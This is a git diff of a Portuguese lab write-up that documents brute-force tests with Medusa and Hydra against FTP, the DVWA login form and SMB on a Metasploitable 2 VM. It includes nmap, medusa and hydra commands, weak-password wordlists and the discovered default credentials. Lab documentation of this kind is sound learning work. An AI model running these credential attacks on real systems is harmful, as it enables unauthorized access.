@@ -18,17 +18,26 @@ Documentar os estudos e testes realizados em ambiente controlado sobre ataques d
 | **Kali Linux** | Máquina Atacante | Kali Linux | `[ex: 192.168.56.102]` | Ferramentas Medusa e Hydra instaladas |
 | **Metasploitable 2** | Máquina Alvo | Ubuntu (vulnerável) | `[ex: 192.168.56.101]` | Serviços FTP, SMB e DVWA |
 
-*(Opcional: adicione aqui um print da configuração de rede ou do `ifconfig`/`ip a`)*
-`![Configuração do Ambiente](images/ambiente.png)`
-
 ---
 
 - Visualizando o IP das VMs
 
 Kali linux (atacante)
 ```bash
-ip a
-```
+┌──(gleiciane㉿Kali)-[~]
+└─$ ip a
+1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000
+    link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
+    inet 127.0.0.1/8 scope host lo
+       valid_lft forever preferred_lft forever
+    inet6 ::1/128 scope host noprefixroute 
+       valid_lft forever preferred_lft forever
+2: eth0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc fq_codel state UP group default qlen 1000
+    link/ether 08:00:27:ae:88:ff brd ff:ff:ff:ff:ff:ff
+    inet 192.168.56.102/24 brd 192.168.56.255 scope global dynamic noprefixroute eth0
+       valid_lft 457sec preferred_lft 457sec
+    inet6 fe80::a00:27ff:feae:88ff/64 scope link noprefixroute 
+       valid_lft forever preferred_lft forever
 
 Metasploitable 2 (alvo)
 ```bash
@@ -48,28 +57,27 @@ ping -c 3 192.168.56.101
 
 **O que é:** O FTP (*File Transfer Protocol*) é um protocolo de transferência de arquivos que não possui criptografia. O uso de senhas fracas em conjunto com o FTP é uma combinação muito vulnerável a ataques de força bruta e dicionário.
 
-**O que foi observado:** Para este ataque, primeiro verifiquei portas abertas e as versões dos serviços para ver quais estavam vulneráveis. Em seguida, criei wordlists de usuários e senhas. Para o ataque, usei a ferramenta **Medusa** e, após um teste bem-sucedido, encontrei as credenciais (`msfadmin` / `msfadmin`). Depois disso, fiz a conexão FTP, validando assim meu acesso.
+**O que foi observado:** Para este teste, primeiro verifiquei portas abertas e as versões dos serviços para ver quais estavam vulneráveis. Em seguida, criei wordlists de usuários e senhas. Para o ataque, usei a ferramenta **Medusa** e, após um teste bem-sucedido, encontrei as credenciais (`msfadmin` / `msfadmin`). Depois disso, fiz a conexão FTP, validando assim meu acesso.
 
 **Evidência:**  
-![Teste FTP](images/ftp.png)
 
-Verificar portas abertas e versões dos serviços (`verificando portas abertas.PNG`)
+Verificando portas abertas e versões dos serviços
 ```bash
 nmap -sV -p 21,22,80,139,445 192.168.56.101
 ```
 
-Criar wordlists para FTP (`Criando wordlists de usuários e senhas.PNG`)
+Criando wordlists para FTP
 ```bash
 echo -e "admin\nmsfadmin\nmaria\njoao\nroot" > usuários.txt
 echo -e "123456\npassword\nmsfadmin\nadmin" > senhas.txt
 ```
 
-Ataque de força bruta no FTP com Medusa (`encontrando senhas.PNG`)
+Ataque de força bruta no FTP com Medusa
 ```bash
 medusa -h 192.168.56.101 -U usuários.txt -P senhas.txt -M ftp -t 10
 ```
 
-Conectar via FTP (`conexão ftp.PNG` / `Acesso ftp bem sucedido.PNG`)
+Conexão via FTP bem-sucedida
 ```bash
 ftp 192.168.56.101
 ```
@@ -80,10 +88,13 @@ ftp 192.168.56.101
 
 **O que é:** O DVWA (*Damn Vulnerable Web Application*) é uma aplicação web em PHP/MySQL feita com o objetivo de testar vulnerabilidades. A autenticação em formulários web funciona enviando os dados (usuário e senha) via requisição HTTP `POST` para o servidor validar.
 
-**O que foi observado:** Para esse ataque, reutilizei wordlists anteriormente criadas para o ataque de força bruta no FTP. Escolhi a ferramenta **Hydra** para automatizar as tentativas de login no formulário do DVWA, testando automaticamente várias combinações de usuários e senhas até encontrar uma válida (`admin` / `password`). Por fim, obtive sucesso em validar meu acesso no formulário com as credenciais encontradas.
+**O que foi observado:** Para este teste, reutilizei wordlists anteriormente criadas para o ataque de força bruta no FTP. Escolhi a ferramenta **Hydra** para automatizar as tentativas de login no formulário do DVWA, testando automaticamente várias combinações de usuários e senhas até encontrar uma válida (`admin` / `password`). Por fim, obtive sucesso em validar meu acesso no formulário com as credenciais encontradas.
 
-**Evidência:**  
-![Teste DVWA](images/dvwa.png)
+**Evidência:** 
+
+
+<img width="787" height="791" alt="Formulário DVWA" src="https://github.com/user-attachments/assets/2ff9d4fa-2a2d-4ef2-8128-1e96e62519d7" />
+
 
 Wordlists
 ```bash
@@ -99,6 +110,8 @@ hydra -L usuários.txt -P senhas.txt 192.168.56.101 http-post-form "/dvwa/login.
 Autenticando no formulário
 
 
+<img width="799" height="804" alt="Acesso DVWA bem sucedido" src="https://github.com/user-attachments/assets/2216e9b9-66eb-4458-b84b-5544622212a4" />
+
 
 ---
 
@@ -106,7 +119,7 @@ Autenticando no formulário
 
 **O que é:** O SMB (*Server Message Block*) é um protocolo de compartilhamento de arquivos através da rede; com ele é possível acessar arquivos, pastas, impressoras, etc. O SMB quando mal configurado, pode se tornar um alvo constante de ataques de *password spraying*, também conhecido como pulverização de senhas. Neste ataque, o invasor testa uma senha por vez para múltiplos usuários, tornando assim o ataque quase imperceptível.
 
-**O que foi observado:** Para este ataque, fiz uma enumeração de usuários e criei um arquivo para salvar a saída com a lista de usuários encontrados. Em seguida, visualizei o arquivo com os nomes de usuários e criei uma wordlist com alguns nomes descobertos na enumeração e outra wordlist com senhas publicamente conhecidas como fracas e padrão. Usei o **Medusa** como ferramenta para o ataque e obtive um resultado bem-sucedido, encontrando a combinação (`msfadmin` / `msfadmin`). Por último, validei o meu acesso.
+**O que foi observado:** Para este teste, fiz uma enumeração de usuários e criei um arquivo para salvar a saída com a lista de usuários encontrados. Em seguida, visualizei o arquivo com os nomes de usuários e criei uma wordlist com alguns nomes descobertos na enumeração e outra wordlist com senhas publicamente conhecidas como fracas e padrão. Usei o **Medusa** como ferramenta para o ataque e obtive um resultado bem-sucedido, encontrando a combinação (`msfadmin` / `msfadmin`). Por último, validei o meu acesso.
 
 **Evidência:**
 
